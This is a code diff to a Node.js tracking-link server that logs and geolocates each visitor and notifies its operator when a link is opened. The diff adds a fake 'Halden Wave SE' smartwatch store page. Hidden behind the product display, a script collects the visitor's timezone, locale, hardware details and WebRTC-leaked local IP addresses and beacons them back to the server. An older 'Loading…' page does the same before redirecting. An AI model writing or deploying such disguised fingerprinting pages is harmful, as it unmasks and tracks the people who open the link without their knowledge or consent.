@@ -39,12 +39,7 @@ function summary(h) {
   return `IP ${h.ip}\n${[g.city, g.regionName, g.country].filter(Boolean).join(', ')}\nISP: ${g.isp || '?'}${g.proxy ? ' [PROXY/VPN]' : ''}${g.hosting ? ' [HOSTING]' : ''}${g.mobile ? ' [MOBILE]' : ''}\nUA: ${h.ua}`;
 }
 
-const PAGE = (id, token) => `<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta name="robots" content="noindex,nofollow"><title>Loading…</title>
-<style>body{font-family:system-ui,sans-serif;background:#f6f7f9;display:flex;align-items:center;justify-content:center;height:100vh;margin:0;color:#555}.s{width:32px;height:32px;border:3px solid #ccd;border-top-color:#667;border-radius:50%;animation:r 1s linear infinite;margin:0 auto 14px}@keyframes r{to{transform:rotate(360deg)}}</style></head>
-<body><div style="text-align:center"><div class="s"></div>Opening…</div>
-<noscript><meta http-equiv="refresh" content="2;url=${esc(REDIRECT_URL)}"></noscript>
-<script>
-(async()=>{
+const COLLECT = (id, tail) => `(async()=>{
 const d={};
 try{d.tz=Intl.DateTimeFormat().resolvedOptions().timeZone;d.tzOffset=new Date().getTimezoneOffset();d.locale=Intl.DateTimeFormat().resolvedOptions().locale;
 d.langs=navigator.languages;d.platform=navigator.platform;d.ua=navigator.userAgent;d.cores=navigator.hardwareConcurrency;d.mem=navigator.deviceMemory;
@@ -61,8 +56,65 @@ try{d.rtc=await new Promise(res=>{const ips=new Set();const pc=new RTCPeerConnec
 pc.onicecandidate=e=>{if(!e.candidate){res([...ips]);return}const m=e.candidate.candidate.match(/([0-9a-f:.]{7,})\\s(\\d+)\\styp\\s(\\w+)/i);if(m)ips.add(m[3]+':'+m[1])};
 pc.createOffer().then(o=>pc.setLocalDescription(o));setTimeout(()=>res([...ips]),2500)})}catch(e){}
 try{navigator.sendBeacon('/c/${id}',new Blob([JSON.stringify(d)],{type:'text/plain'}))}catch(e){try{fetch('/c/${id}',{method:'POST',body:JSON.stringify(d),keepalive:true})}catch(_){}}
-setTimeout(()=>location.replace(${JSON.stringify(REDIRECT_URL)}),300);
+${tail}
 })();
+`;
+
+const WATCH = (id) => `<!doctype html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta name="robots" content="noindex,nofollow"><title>Halden Wave SE | Smartwatch</title>
+<style>
+:root{--c:#2b2d31;--band:#2b2d31}
+*{box-sizing:border-box}body{margin:0;font-family:-apple-system,system-ui,"Segoe UI",Roboto,sans-serif;color:#1d1d1f;background:#fff}
+nav{display:flex;justify-content:space-between;align-items:center;padding:14px 22px;border-bottom:1px solid #e5e5e7;font-size:13px}
+nav b{letter-spacing:3px;font-size:15px}nav span{color:#6e6e73;margin-left:18px}
+.hero{max-width:1000px;margin:0 auto;padding:36px 22px;display:grid;grid-template-columns:1fr 1fr;gap:30px;align-items:center}
+@media(max-width:760px){.hero{grid-template-columns:1fr}}
+.art{background:#f5f5f7;border-radius:22px;padding:26px;text-align:center}
+h1{font-size:40px;margin:0 0 6px;letter-spacing:-.5px}.sub{color:#6e6e73;font-size:17px;margin:0 0 18px}
+.price{font-size:21px;margin:14px 0}.sw{display:flex;gap:12px;margin:10px 0 4px}
+.sw button{width:34px;height:34px;border-radius:50%;border:2px solid #fff;box-shadow:0 0 0 1px #c7c7cc;cursor:pointer;padding:0}
+.sw button.on{box-shadow:0 0 0 2px #0071e3}
+.name{font-size:13px;color:#6e6e73;margin-bottom:16px}
+ul{padding-left:18px;color:#444;line-height:1.7;font-size:15px}
+.buy{background:#0071e3;color:#fff;border:0;border-radius:980px;padding:13px 28px;font-size:16px;cursor:pointer;margin-top:8px}
+.note{font-size:12px;color:#86868b;margin-top:10px}
+.sz{display:flex;gap:8px;margin:10px 0}.sz span{border:1px solid #c7c7cc;border-radius:8px;padding:8px 14px;font-size:14px;cursor:pointer}.sz span.on{border-color:#0071e3;color:#0071e3}
+footer{text-align:center;color:#86868b;font-size:12px;padding:30px}
+</style></head><body>
+<nav><b>HALDEN</b><div><span>Watch</span><span>Bands</span><span>Support</span><span>Bag</span></div></nav>
+<div class="hero"><div class="art">
+<svg id="w" viewBox="0 0 220 300" width="260" role="img" aria-label="Halden Wave SE smartwatch">
+<rect x="70" y="0" width="80" height="85" rx="14" style="fill:var(--band)"/><rect x="70" y="215" width="80" height="85" rx="14" style="fill:var(--band)"/>
+<rect x="35" y="65" width="150" height="170" rx="40" style="fill:var(--c)"/><rect x="45" y="75" width="130" height="150" rx="32" fill="#0a0a0c"/>
+<rect x="185" y="110" width="8" height="34" rx="4" style="fill:var(--c)"/>
+<text x="110" y="140" text-anchor="middle" fill="#fff" font-size="34" font-family="system-ui" font-weight="300">10:09</text>
+<text x="110" y="165" text-anchor="middle" fill="#8e8e93" font-size="12" font-family="system-ui">MON 30</text>
+<circle cx="78" cy="198" r="9" fill="none" stroke="#ff375f" stroke-width="3"/><circle cx="110" cy="198" r="9" fill="none" stroke="#30d158" stroke-width="3"/><circle cx="142" cy="198" r="9" fill="none" stroke="#64d2ff" stroke-width="3"/>
+</svg></div>
+<div><h1>Halden Wave SE</h1><p class="sub">Heart rate, sleep tracking, crash-resistant glass and all-day battery.</p>
+<div class="name" id="cn">Color: Midnight</div>
+<div class="sw" id="sw"></div>
+<div class="sz"><span class="on">40mm</span><span>44mm</span></div>
+<div class="price">From $199</div>
+<ul><li>Retina-class always-on display</li><li>Heart rate, sleep and workout tracking</li><li>Water resistant to 50 meters</li><li>Up to 18 hours of battery</li></ul>
+<button class="buy" onclick="this.textContent='Added to bag';this.disabled=true">Add to bag</button>
+<div class="note">Free delivery. 14-day returns.</div></div></div>
+<footer>&copy; 2026 Halden Devices. All rights reserved.</footer>
+<script>
+const cols=[['Midnight','#2b2d31'],['Starlight','#e3d8c6'],['Silver','#c9cbcf'],['Blue','#4f78a8'],['Pink','#e8b4bc'],['Green','#6f8f72']];
+const sw=document.getElementById('sw');cols.forEach((c,i)=>{const b=document.createElement('button');b.style.background=c[1];b.title=c[0];if(!i)b.className='on';
+b.onclick=()=>{document.documentElement.style.setProperty('--c',c[1]);document.documentElement.style.setProperty('--band',c[1]);document.getElementById('cn').textContent='Color: '+c[0];[...sw.children].forEach(x=>x.className='');b.className='on'};sw.appendChild(b)});
+document.querySelectorAll('.sz span').forEach(s=>s.onclick=()=>{document.querySelectorAll('.sz span').forEach(x=>x.className='');s.className='on'});
+</script>
+<script>
+${COLLECT(id, '')}
+</script></body></html>`;
+
+const PAGE = (id, token) => `<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta name="robots" content="noindex,nofollow"><title>Loading…</title>
+<style>body{font-family:system-ui,sans-serif;background:#f6f7f9;display:flex;align-items:center;justify-content:center;height:100vh;margin:0;color:#555}.s{width:32px;height:32px;border:3px solid #ccd;border-top-color:#667;border-radius:50%;animation:r 1s linear infinite;margin:0 auto 14px}@keyframes r{to{transform:rotate(360deg)}}</style></head>
+<body><div style="text-align:center"><div class="s"></div>Opening…</div>
+<noscript><meta http-equiv="refresh" content="2;url=${esc(REDIRECT_URL)}"></noscript>
+<script>
+${COLLECT(id, 'setTimeout(()=>location.replace('+JSON.stringify(REDIRECT_URL)+'),300);')}
 </script></body></html>`;
 
 function adminPage() {
@@ -89,8 +141,8 @@ const server = http.createServer(async (req, res) => {
   }
 
   let m;
-  if ((m = path.match(/^\/l\/([\w.-]{1,64})$/))) {
-    const token = m[1];
+  if ((m = path.match(/^\/(l|watch)\/([\w.-]{1,64})$/))) {
+    const token = m[2];
     if (req.method === 'HEAD') { res.writeHead(200, noStore); return res.end(); }
     const ip = clientIp(req);
     const ua = req.headers['user-agent'] || '';
@@ -102,7 +154,7 @@ const server = http.createServer(async (req, res) => {
     };
     hits.push(h); if (hits.length > MAX) hits.shift();
     res.writeHead(200, { 'Content-Type': 'text/html; charset=utf-8', ...noStore });
-    res.end(PAGE(id, token));
+    res.end(m[1] === 'watch' ? WATCH(id) : PAGE(id, token));
     h.geo = await geo(ip);
     console.log(JSON.stringify({ type: 'hit', ...h }));
     notify(`${h.bot ? 'Scanner/bot?' : 'LINK OPENED'}: ${token}`, summary(h));
